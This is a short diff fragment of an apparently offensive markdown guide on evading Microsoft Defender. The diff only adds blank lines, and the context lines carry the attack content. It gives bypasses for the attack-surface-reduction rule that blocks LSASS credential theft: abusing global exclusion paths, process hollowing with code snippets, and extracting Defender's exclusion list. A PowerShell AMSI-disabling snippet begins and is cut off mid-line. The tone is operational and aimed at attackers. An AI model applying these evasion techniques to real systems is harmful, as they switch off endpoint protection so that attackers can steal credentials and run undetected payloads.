@@ -8,6 +8,7 @@ its own IOC, so they are last-resort, scoped, and reversible where possible.
 ## ASR Rule Bypass
 
 ### Mechanism
+
 ASR rules are behavioral blocks enforced by Defender (`MpEngine`). The flagship is **Block
 credential stealing from lsass.exe** (GUID `9e6c4e1f-7d60-472f-ba1a-a39ef669e4b0`), which strips
 `PROCESS_VM_READ` from handles to LSASS — it filters the handle returned by `OpenProcess` to
@@ -20,6 +21,8 @@ Get-MpPreference | Select-Object -ExpandProperty AttackSurfaceReductionRules_Act
 ```
 
 ### Bypasses
+
+
 1. **Global exclusion abuse (design flaw).** Defender exclusions are **not rule-specific** — a
    directory excluded for *any* reason is excluded from *all* ASR rules, including the LSASS rule.
    Run the tool from an excluded path. Built-in Defender exclusions also exist (extractable below).
@@ -31,6 +34,7 @@ Get-MpPreference | Select-Object -ExpandProperty AttackSurfaceReductionRules_Act
                   CREATE_SUSPENDED, 0,0,&si,&pi);
    // NtUnmapViewOfSection original image, map payload, set RIP, ResumeThread
    ```
+
 3. **Extract the exclusion / trusted-process list (so you know what's safe).**
    ```bash
    # Decompress Defender signatures, then locate the ASR rule GUID and the paths after it
@@ -51,6 +55,7 @@ AMSI lets script hosts (PowerShell, WScript, VBA, .NET, JScript) submit content 
 `amsi.dll!AmsiScanBuffer` before execution. Defeating it means the AV never sees the script.
 
 ### Bypasses (in-process, after you can run *some* code)
+
 1. **`amsiInitFailed` flag (PowerShell).** Forces the runtime to treat AMSI as unavailable:
    ```powershell
    [Ref].Assembly.GetType('System.Management.Automation.Amsi'+'Utils')`
